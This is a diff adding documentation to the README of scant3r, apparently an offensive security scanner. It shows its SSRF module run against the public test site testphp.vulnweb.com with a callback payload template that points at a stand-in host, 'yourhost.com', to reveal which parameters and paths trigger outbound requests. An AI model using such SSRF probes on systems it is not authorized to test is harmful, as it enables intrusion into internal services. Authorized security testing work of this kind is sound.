@@ -52,6 +52,12 @@ you can use `-R` option for generate random user agents
 $ echo "http://testphp.vulnweb.com/showimage.php" | ./scant3r.py -m lorsrf --method PUT,POST,DELETE -R
 ```
 
+need more informations about the target (parameter , endpoint  , host)
+
+```
+$ echo "http://testphp.vulnweb.com/showimage.php" | ./scant3r.py -m lorsrf -x 'http://%PARAM%.yourhost.com%PATH%'
+payload : http://file.yourhost.com/v0.1/api/sender
+```
 ### Demo
 
 https://user-images.githubusercontent.com/45688522/128533776-fdbb0ba1-aab7-46ae-8b9d-126ce3433508.mp4
